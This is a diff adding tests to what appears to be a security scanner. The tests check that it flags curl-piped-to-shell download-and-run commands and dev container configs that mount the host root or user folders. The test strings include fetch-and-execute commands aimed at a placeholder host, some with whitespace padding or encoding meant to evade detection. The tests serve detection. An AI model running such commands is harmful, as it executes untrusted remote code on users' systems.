@@ -299,3 +299,23 @@ test('a dev container that mounts the host root or the users folder is a FAIL (a
   const ok = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', mounts: ['source=vol,target=/data,type=volume'] }) })
   assert.ok(!ok.some(f => f.id === 'AUTORUN-DEVCONTAINER-MOUNTS'), ids(ok))
 })
+
+// Verification of the audit fixes (before 1.0.1).
+test('download-and-run padded with any amount of whitespace, a long URL, or written as a substitution is caught; near misses are not', () => {
+  const c = j('cur', 'l')
+  for (const yes of [`${c} -s x.invalid/p |${'\n'.repeat(1100)}sh`, `${c} "x.invalid/p?${'a'.repeat(5000)}" | sh`, 'echo aGk= | base64 -di | sh',
+    `sh -c "$(${c} -fsSL x.invalid/i)"`, `bash <(${c} -s x.invalid/i)`, `${c} -s x.invalid/i | /bin/sh`, `${c} -s x.invalid/i | sudo -E bash`,
+    `${c} -s x.invalid/i | python3`, `${c} -s x.invalid/p \\\n | sh`]) assert.ok(fetchAndRun(yes), JSON.stringify(yes.slice(0, 60)))
+  for (const no of ['powershell -Command Get-Content -Encoding utf8 x', 'pwsh -NoProfile -Environment x', 'base64 > f && docker run -d img',
+    `${c} -s https://api.example.com/status; node scripts/check.js`, `VERSION=$(${c} -s https://api.example.com/v)`]) assert.ok(!fetchAndRun(no), no)
+})
+
+test('dev container mounts are compared after normalizing the path, and an anonymous volume is not a host mount', async () => {
+  for (const conf of [{ mounts: ['source=/.,target=/h,type=bind'] }, { mounts: ['source=/Users/${localEnv:USER},target=/h,type=bind'] },
+    { mounts: ['source=/home/${localEnv:USER},target=/h,type=bind'] }, { runArgs: ['-v/:/host'] }, { runArgs: ['--mount', 'type=bind,src=/,dst=/h'] }]) {
+    const r = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', ...conf }) })
+    assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER-MOUNTS'), `${JSON.stringify(conf)} ${ids(r)}`)
+  }
+  const anon = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', runArgs: ['-v', '/Users'] }) })
+  assert.ok(!anon.some(f => f.id === 'AUTORUN-DEVCONTAINER-MOUNTS'), ids(anon))
+})
